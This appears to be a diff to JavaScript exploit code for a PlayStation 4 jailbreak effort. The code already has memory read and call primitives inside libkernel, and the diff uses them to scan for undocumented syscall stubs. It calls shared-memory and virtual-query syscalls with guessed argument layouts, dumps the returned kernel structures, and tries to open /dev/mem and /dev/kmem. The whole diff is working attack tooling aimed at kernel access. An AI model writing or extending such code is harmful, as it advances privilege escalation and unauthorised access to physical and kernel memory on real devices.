@@ -1338,7 +1338,7 @@ async function attempt(ctx, opts) {
       const _lk2 = host().libkernelBase;
       if (_lk2) {
         const _ext_limit = 0x40000; // 256 KB
-        const _ext_probes = [533, 622, 629, 653, 654, 655, 656, 657, 547];
+        const _ext_probes = [533, 622, 629, 653, 654, 655, 656, 657, 547, 658, 659, 660, 661, 662, 663, 664, 665, 666, 667, 668, 669, 670];
         const _extFound = {};
         for (let _o = 0; _o < _ext_limit; _o += 4) {
           const _q = _sp2.read8(_lk2.add32(_o));
@@ -1515,40 +1515,118 @@ async function attempt(ctx, opts) {
           say(_bpel); STATE.surfLines.push(_bpel);
         } }
 
-        // physhm(629) types 0,1,2,3 — type=0xb is intentionally invalid (panic trigger)
-        // struct physhm_param { uint32 type; ... } 32 bytes
-        if (_extFound[629] !== undefined) { try {
-          const _phsa2 = _lk2.add32(_extFound[629]);
-          for (let _pt2 = 0; _pt2 <= 3; _pt2++) {
-            const _ppa2 = alloc(32); wipe(_ppa2, 32);
-            _ppa2.dv.setUint32(0, _pt2, true);
-            const _ppr2 = host().callAddr(_phsa2, [_ppa2.at, 0x200000, 0]).i32;
-            const _ppl2 = "[phys] physhm(629) type=" + _pt2 + " rv=" + _ppr2 + " e=" + host().errno();
-            say(_ppl2); STATE.surfLines.push(_ppl2);
-            if (_ppr2 >= 0) { sc(S.close, _ppr2); break; }
-            // stop if we hit something other than EINVAL/EPERM
-            const _pperr = host().errno();
-            if (_pperr !== 22 && _pperr !== 1 && _pperr !== 78) break;
+        // --- run16: blockpool variants 658-670, physhm fix, vmquery fix, /dev/mem ---
+
+        // A) blockpool variant syscall scan (move/protect/recreate found in kdump strings)
+        if (_extFound[653] !== undefined) { try {
+          const _bp16open = _lk2.add32(_extFound[653]);
+          const _bp16names = {658:'bpmove',659:'bpprotect',660:'bptprot',661:'bprecreate',
+                              662:'bp662',663:'bp663',664:'bp664',665:'bp665',666:'bp666',
+                              667:'bp667',668:'bp668',669:'bp669',670:'bp670'};
+          const _bp16list = [658,659,660,661,662,663,664,665,666,667,668,669,670];
+          for (const _scn of _bp16list) {
+            if (_extFound[_scn] === undefined) continue;
+            STATE.stubs[_scn] = _lk2.add32(_extFound[_scn]);
+            const _nm = _bp16names[_scn] || ('sc'+_scn);
+            STATE.surfLines.push("[bp16] stub found: " + _nm + "(" + _scn + ") off=0x" + _extFound[_scn].toString(16));
+            const _bfd = host().callAddr(_bp16open, [0, 0, 0]).i32;
+            if (_bfd < 0) { STATE.surfLines.push("[bp16] open fail for " + _nm); continue; }
+            const _br = sc(_scn, _bfd, 0x1000, 0x10000003|0, 0).i32;
+            STATE.surfLines.push("[bp16] " + _nm + " rv=" + _br + " e=" + host().errno());
+            sc(S.close, _bfd);
           }
-        } catch(_ppe2) { say("[phys] physhm ex: " + _ppe2.message); } }
+        } catch(_e16) { STATE.surfLines.push("[bp16] ex: " + _e16.message); } }
 
-        // vmquery(547) with real args: query_memory_protection(addr, len, prot_out, flags)
-        // try with the libkernelBase address (known mapped, known readable)
-        if (_extFound[547] !== undefined) { try {
-          const _qsa2 = _lk2.add32(_extFound[547]);
-          const _qprot = alloc(4); wipe(_qprot, 4);
-          const _qr2 = host().callAddr(_qsa2, [_lk2, 0x1000, _qprot.at, 0]).i32;
-          const _ql2 = "[vm] vmquery(547) lkBase rv=" + _qr2 + " prot=0x" + _qprot.dv.getUint32(0,true).toString(16) + " e=" + host().errno();
-          say(_ql2); STATE.surfLines.push(_ql2);
-        } catch(_qe2) { say("[vm] vmquery ex: " + _qe2.message); } }
+        // B) physhm(629) run16 fix
+        // prev: struct-based (ptr, 0x200000, 0) types 0-3 all EINVAL
+        // try: 1-arg (direct type int), 2-arg (type, size), struct with size in struct[8]
+        if (_extFound[629] !== undefined) { try {
+          const _phsa3 = _lk2.add32(_extFound[629]);
+          // B1: 1-arg: physhm(type) — maybe wrapper takes just type
+          let _ph16ok = false;
+          for (let _t1 = 0; _t1 <= 7 && !_ph16ok; _t1++) {
+            const _r1 = host().callAddr(_phsa3, [_t1]).i32;
+            const _e1 = host().errno();
+            STATE.surfLines.push("[ph16] 1arg t=" + _t1 + " rv=" + _r1 + " e=" + _e1);
+            if (_r1 >= 0) { sc(S.close, _r1); _ph16ok = true; }
+          }
+          // B2: 2-arg: physhm(type, size)
+          if (!_ph16ok) {
+            for (const _tp2 of [0, 1, 2, 3]) {
+              for (const _sz2 of [0x1000, 0x200000]) {
+                const _r2 = host().callAddr(_phsa3, [_tp2, _sz2]).i32;
+                const _e2 = host().errno();
+                STATE.surfLines.push("[ph16] 2arg t=" + _tp2 + " sz=0x" + _sz2.toString(16) + " rv=" + _r2 + " e=" + _e2);
+                if (_r2 >= 0) { sc(S.close, _r2); _ph16ok = true; break; }
+              }
+              if (_ph16ok) break;
+            }
+          }
+          // B3: struct with size field populated at offset 8 (maybe: {type, pad, phys_off, size})
+          if (!_ph16ok) {
+            for (let _tp3 = 0; _tp3 <= 3 && !_ph16ok; _tp3++) {
+              const _sp3 = alloc(32); wipe(_sp3, 32);
+              _sp3.dv.setUint32(0, _tp3, true);    // type
+              _sp3.dv.setUint32(4, 0, true);        // pad
+              // offset 8 = phys_offset (leave 0), offset 16 = size lo-word
+              _sp3.dv.setUint32(16, 0x200000, true);
+              const _r3 = host().callAddr(_phsa3, [_sp3.at, 0x200000, 0]).i32;
+              const _e3 = host().errno();
+              STATE.surfLines.push("[ph16] struct3 t=" + _tp3 + " rv=" + _r3 + " e=" + _e3);
+              if (_r3 >= 0) { sc(S.close, _r3); _ph16ok = true; }
+            }
+          }
+        } catch(_e629) { STATE.surfLines.push("[ph16] physhm ex: " + _e629.message); } }
 
-        // 547 query_memory_protection
+        // C) vmquery(547) run16 fix
+        // PS4 sceKernelVirtualQuery(addr, flags, &SceKernelVirtualQueryInfo, infoSize)
+        // SceKernelVirtualQueryInfo: 3×ptr(24) + 6×u32(24) + name[32] = ~0x54, padded 0x58
+        // prev: passed flags=0x1000 (should be 0), infoSize=0 (should be struct size)
         if (_extFound[547] !== undefined) { try {
-          const _qsa = _lk2.add32(_extFound[547]);
-          const _qr = host().callAddr(_qsa, [0, 0, 0, 0]).i32;
-          const _ql = "[surf-ext] vmquery(547) rv=" + _qr + " e=" + host().errno();
-          say(_ql); STATE.surfLines.push(_ql);
-        } catch(_qe) { say("[surf-ext] vmquery ex: " + _qe.message); } }
+          const _vqsa3 = _lk2.add32(_extFound[547]);
+          let _vq16ok = false;
+          for (const _vsz of [0x50, 0x54, 0x58, 0x60]) {
+            const _vb = alloc(_vsz + 8); wipe(_vb, _vsz + 8);
+            // (addr, flags=0, &info, infoSize)
+            const _vr = host().callAddr(_vqsa3, [_lk2, 0, _vb.at, _vsz]).i32;
+            const _ve = host().errno();
+            STATE.surfLines.push("[vq16] sz=0x" + _vsz.toString(16) + " rv=" + _vr + " e=" + _ve);
+            if (_vr === 0) {
+              _vq16ok = true;
+              // dump raw struct as hex u32s
+              const _hx = [];
+              for (let _bi = 0; _bi < _vsz; _bi += 4) {
+                _hx.push(_vb.dv.getUint32(_bi, true).toString(16).padStart(8,'0'));
+              }
+              STATE.surfLines.push("[vq16] data: " + _hx.join(' '));
+              // also try querying a stack/heap addr (host().p.addr or 0x1000000)
+              const _vb2 = alloc(_vsz + 8); wipe(_vb2, _vsz + 8);
+              const _vr2 = host().callAddr(_vqsa3, [0x1000000, 0, _vb2.at, _vsz]).i32;
+              STATE.surfLines.push("[vq16] heapQ rv=" + _vr2 + " e=" + host().errno());
+              if (_vr2 === 0) {
+                const _hx2 = [];
+                for (let _bi2 = 0; _bi2 < _vsz; _bi2 += 4) {
+                  _hx2.push(_vb2.dv.getUint32(_bi2, true).toString(16).padStart(8,'0'));
+                }
+                STATE.surfLines.push("[vq16] heap: " + _hx2.join(' '));
+              }
+              break;
+            }
+          }
+          if (!_vq16ok) STATE.surfLines.push("[vq16] all sizes EINVAL");
+        } catch(_e547) { STATE.surfLines.push("[vq16] vmq ex: " + _e547.message); } }
+
+        // D) /dev/mem + /dev/kmem — physical/kernel memory devices
+        { try {
+          const _devlist = ["/dev/mem", "/dev/kmem"];
+          for (const _dn of _devlist) {
+            const _dc = cstr(_dn);
+            const _df = sc(S.open, _dc.at, 0).i32;
+            const _de = host().errno();
+            STATE.surfLines.push("[dev16] open(" + _dn + ") fd=" + _df + " e=" + _de);
+            if (_df >= 0) sc(S.close, _df);
+          }
+        } catch(_ede) { STATE.surfLines.push("[dev16] dev ex: " + _ede.message); } }
 
       }
     } catch(e) { say("[direct] ext-scan ex: " + e.message); } }
